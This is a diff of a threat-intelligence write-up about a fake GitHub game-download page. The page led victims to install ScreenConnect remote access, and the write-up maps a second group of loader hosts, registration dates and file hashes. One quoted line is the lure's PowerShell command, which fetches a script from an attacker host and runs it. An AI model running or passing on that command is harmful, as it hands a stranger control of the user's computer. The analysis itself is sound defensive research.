@@ -20,7 +20,7 @@ The page looks like a game download, with the title, the cover picture and a lis
 "game";iex (irm cmcfd[.]stream?t=setup)
 ```
 
-The line fetches a script and runs it on the spot, and the reader never sees its contents. The same box says the game will start from the desktop afterwards, yet there it names Animal Crossing New Horizons, so the text was probably reused from another page. We also found a second GitHub page under the name of a Pokémon game that pointed at the same host, and it was already gone when we looked.
+The line fetches a script and runs it on the spot, and the reader never sees its contents. The same box says the game will start from the desktop afterwards, yet there it names Animal Crossing New Horizons, so the text was probably reused from another page. A second GitHub page, under the name of a Pokémon game, pointed at the same host and was already gone when we looked.
 
 ## How the attack works
 
@@ -78,11 +78,17 @@ The installer also includes the standard parts that let ScreenConnect work at th
 
 ## Infrastructure
 
-On 2026-12-11 the three host names used in this attack, `cmcfd[.]stream`, `sc[.]cmcfd[.]us` and `relay[.]cmcfd[.]us`, resolved to the same address, `185.161.209[.]195`. Both domains, `cmcfd[.]stream` and `cmcfd[.]us`, were registered through Cloudflare's registrar on 2026-12-01 and use the same two Cloudflare name servers. That suggests they were bought in one order, although the records do not show by whom.
+On 2026-12-11 the three host names used in this attack, `cmcfd[.]stream`, `sc[.]cmcfd[.]us` and `relay[.]cmcfd[.]us`, resolved to the same address, `185.161.209[.]195`. Both domains, `cmcfd[.]stream` and `cmcfd[.]us`, were registered together through Cloudflare's registrar on 2026-12-01 and use the same two Cloudflare name servers. That suggests they were bought in one order, although the records do not show by whom.
 
 The indicator list also holds a second group of hosts, which belongs to a different PowerShell script and not to the ScreenConnect installer. On 2026-12-11 `cmcfd[.]cfd`, which has nearly the same name as the delivery host, served that script to us. We ran it in part in our sandbox and read the rest. It is written to download a password-protected archive and start the program inside. From the parts of that program we read, without running it, we judge it to be a loader that takes orders from a server. We did not contact the main server named in it, `moooooooooooops[.]cv`.
 
-Six more hosts appear in public urlscan.io scans between 2026-10-18 and 2026-11-30, serving the same archive path from `2.26.150[.]12`, the address that `cmcfd[.]cfd` also used. We did not analyse their archives, and our own requests on 2026-12-12 got no file. Nothing we found shows that the two groups are run by the same people.
+Six more hosts, `gitrm[.]sbs`, `gitview[.]sbs`, `viewgit[.]sbs`, `gitsl[.]xyz`, `kernelscv[.]cfd` and `nkrnl[.]cfd`, appear in public urlscan.io scans between 2026-10-18 and 2026-11-30, serving an archive at `/assets/2.zip` from `2.26.150[.]12`, the address that `cmcfd[.]cfd` also used. We did not analyse their archives, and our own requests on 2026-12-12 got no file.
+
+Two next-stage hosts of the same group, `shcmd[.]cfd` and `csrwin[.]cfd`, used that address too. On 2026-12-21 our sandbox ran the first script of `shcmd[.]cfd`, which is 675 bytes long and has the SHA-256 `80404bc84994f772361ae12cc6344491080e43e3a89d5185d19174b808df81c1`. It fetches a second script from the same host, and our page on the [encrypted PowerShell kit](../encrypted-powershell-kit/) describes what that script does.
+
+The hosts on `2.26.150[.]12` were registered through Global Domain Group LLC. `gitrm[.]sbs`, `gitview[.]sbs`, `viewgit[.]sbs` and `gitsl[.]xyz` date from 2026-09-11, `csrwin[.]cfd` from 2026-10-21, `kernelscv[.]cfd` from 2026-10-23, `nkrnl[.]cfd` from 2026-11-18, and `cmcfd[.]cfd` and `shcmd[.]cfd` from 2026-11-30. The server name `moooooooooooops[.]cv` was registered on 2026-11-22.
+
+Nothing we found shows that the two groups are run by the same people.
 
 ### Reach
 
@@ -120,18 +126,19 @@ These come from reading the ScreenConnect scripts and the installer, and the sec
 
 ## How this was found
 
-We found it on 2026-12-11. Both the account's page and the repository date from 2026-12-05.
+We found this page on 2026-12-11 and read its scripts and installer ourselves. Both the account's page and the repository date from 2026-12-05.
 
 ## Limits
 
-We downloaded the ScreenConnect scripts and the installer from `cmcfd[.]stream` and `sc[.]cmcfd[.]us` and did not contact the remote-control service on `relay[.]cmcfd[.]us`, port 8041. For the second group we read the scripts and part of the program they start, and we did not analyse the archives of the six other hosts. We cannot say who runs these hosts, what they did on any computer that ran the command or how many people ran it.
+We downloaded the ScreenConnect scripts and the installer from `cmcfd[.]stream` and `sc[.]cmcfd[.]us` and did not contact the remote-control service on `relay[.]cmcfd[.]us`, port 8041. For the second group we read the scripts and part of the program they start, and we did not analyse the archives of the six other hosts or of `shcmd[.]cfd`. We cannot say who runs these hosts, what they did on any computer that ran the command or how many people ran it.
 
 ## Reading the indicators
 
 - Each host is listed by its role. In the ScreenConnect attack, the delivery host is named in the README command, the installer download host in the second script and the remote-access server in the installer's settings.
-- The other hosts belong to the second group described under Infrastructure. Where their rows say first-stage script or next stage, they mean the script from `cmcfd[.]cfd` and its archive.
+- The other hosts belong to the second group described under Infrastructure. Where their rows say first-stage script or next stage, they mean the scripts and archives described there.
 - The address `2.26.150[.]12` has a row of its own because a public scan of it holds the same page as hosts in that group.
-- The files all come from the ScreenConnect attack. They are the first script, the second script both as downloaded and as written to disk in the sandbox, and the installer. On a real Windows computer the hash of the script on disk may differ.
+- Four of the listed files come from the ScreenConnect attack. They are the first script, the second script both as downloaded and as written to disk in the sandbox, and the installer. On a real Windows computer the hash of the script on disk may differ.
+- The file whose hash begins with `80404bc8` is the first script of `shcmd[.]cfd`, a host of the second group.
 - The installer had the same hash in both of our downloads, but the server may build a new one for each download, so a different hash does not rule it out.
 
 ## Indicators
